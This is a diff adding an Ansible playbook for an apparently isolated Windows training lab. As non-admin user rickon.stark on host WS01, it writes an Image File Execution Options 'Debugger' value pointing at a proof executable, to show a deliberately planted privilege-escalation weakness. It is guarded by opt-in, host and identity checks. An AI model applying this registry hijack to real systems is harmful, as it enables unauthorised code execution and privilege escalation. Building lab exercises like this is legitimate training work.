@@ -1,0 +1,79 @@
+---
+# NORTH WS01 isolated training scenario; no OS IFEO entries or common task modified.
+- name: Test NORTH IFEO weakness from Kali in learner context
+  hosts: ws01
+  gather_facts: false
+  vars:
+    ansible_become_password: "{{ lookup('env', 'NORTH_RICKON_PASSWORD') }}"
+  tasks:
+    - name: Require explicit operator opt-in and Rickon password
+      ansible.builtin.assert:
+        that:
+          - north_topic19_learner_test | default(false) | bool
+          - ansible_become_password | length > 0
+        fail_msg: 'Set NORTH_RICKON_PASSWORD and north_topic19_learner_test=true'
+
+    - name: Test exact IFEO Debugger weakness as non-admin Rickon
+      ansible.windows.win_powershell:
+        script: |
+          $ErrorActionPreference = 'Stop'
+          $Ansible.Changed = $false
+          $computer = Get-CimInstance Win32_ComputerSystem
+          if ($env:COMPUTERNAME -ine 'WS01' -or
+              -not $computer.PartOfDomain -or
+              $computer.Domain -ine 'north.sevenkingdoms.local') {
+              throw 'This operation is restricted to NORTH WS01'
+          }
+          $identity = [Security.Principal.WindowsIdentity]::GetCurrent()
+          $principal = [Security.Principal.WindowsPrincipal]::new($identity)
+          if ($identity.Name -ine 'NORTH\rickon.stark' -or $identity.IsSystem -or
+              $principal.IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) {
+              throw 'Operation did not execute under the expected non-admin Rickon token'
+          }
+          $root = 'C:\Kingdom LPE\IFEO Hijacking'
+          $target = Join-Path $root 'KingdomIfeoProof.exe'
+          $report = Join-Path $root 'KingdomIfeoProof.txt'
+          if (-not (Test-Path -LiteralPath $target -PathType Leaf) -or
+              (Test-Path -LiteralPath $report)) {
+              throw 'IFEO proof fixture is missing or contains stale execution evidence'
+          }
+          $subkey = 'SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\KingdomIfeoTarget.exe'
+          $expected = '"' + $target + '"'
+          $base = [Microsoft.Win32.RegistryKey]::OpenBaseKey(
+              [Microsoft.Win32.RegistryHive]::LocalMachine,
+              [Microsoft.Win32.RegistryView]::Registry64
+          )
+          try {
+              $readKey = $base.OpenSubKey($subkey, $false)
+              if (-not $readKey) { throw 'Scoped IFEO key missing' }
+              try {
+                  if ($readKey.GetValueNames() -contains 'Debugger') {
+                      throw 'IFEO value already exists; refusing stale attempt'
+                  }
+              }
+              finally { $readKey.Dispose() }
+              $writeKey = $base.OpenSubKey(
+                  $subkey,
+                  [Microsoft.Win32.RegistryKeyPermissionCheck]::ReadWriteSubTree,
+                  [System.Security.AccessControl.RegistryRights]::SetValue
+              )
+              if (-not $writeKey) { throw 'Rickon lacks scoped SetValue access' }
+              try {
+                  $writeKey.SetValue('Debugger', $expected,
+                      [Microsoft.Win32.RegistryValueKind]::String)
+              }
+              finally { $writeKey.Dispose() }
+          }
+          finally { $base.Dispose() }
+          $Ansible.Changed = $true
+          Write-Output 'NORTH_TOPIC19_RICKON_NONADMIN=PASS'
+          Write-Output 'NORTH_TOPIC19_RICKON_IFEO_WRITE=PASS'
+      become: true
+      become_method: runas
+      become_user: 'NORTH\rickon.stark'
+      become_flags: 'logon_type=interactive logon_flags=with_profile'
+      register: north_topic19_learner_result
+
+    - name: Show learner-context test result
+      ansible.builtin.debug:
+        var: north_topic19_learner_result.output
